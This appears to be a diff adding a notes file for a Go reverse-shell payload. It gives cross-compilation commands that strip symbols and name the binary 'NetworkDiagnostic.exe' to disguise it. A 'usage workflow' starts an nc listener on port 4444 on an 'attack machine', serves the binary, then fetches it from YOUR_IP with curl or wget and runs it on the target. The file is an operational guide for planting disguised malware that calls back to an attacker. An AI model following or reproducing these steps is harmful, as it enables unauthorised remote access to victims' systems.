@@ -1,0 +1,47 @@
+Common questions:
+- Will it work without Go installed on the target?
+  Yes - Go produces standalone binaries with everything included.
+- Will it be a standalone binary?
+  Yes - No dependencies, no runtime needed.
+- Will it work on Linux?
+  Yes - The same code compiles for both Windows and Linux.
+
+
+# Compilation
+# For Windows 64-bit
+GOOS=windows GOARCH=amd64 go build -ldflags "-s -w" -o NetworkDiagnostic.exe netcheck.go
+
+# For Windows 32-bit  
+GOOS=windows GOARCH=386 go build -ldflags "-s -w" -o NetworkDiagnostic.exe netcheck.go
+
+# For Linux 64-bit
+GOOS=linux GOARCH=amd64 go build -ldflags "-s -w" -o netcheck netcheck.go
+
+# For Linux 32-bit
+GOOS=linux GOARCH=386 go build -ldflags "-s -w" -o netcheck netcheck.go
+
+
+# Optional-Cheking the binary
+# Check if it's truly standalone
+ldd NetworkDiagnostic.exe  # Should show "not a dynamic executable"
+
+# Verify target platform
+file NetworkDiagnostic.exe  # Should show correct architecture
+
+
+# Usage workflow
+# On your Linux attack machine:
+# 1. Start listener
+nc -nvlp 4444
+
+# 2. Serve the binary
+python3 -m http.server 8080
+
+# On target (Windows):
+curl -o NetworkDiagnostic.exe http://YOUR_IP:8080/NetworkDiagnostic.exe
+NetworkDiagnostic.exe
+
+# On target (Linux):  
+wget http://YOUR_IP:8080/netcheck
+chmod +x netcheck
+./netcheck
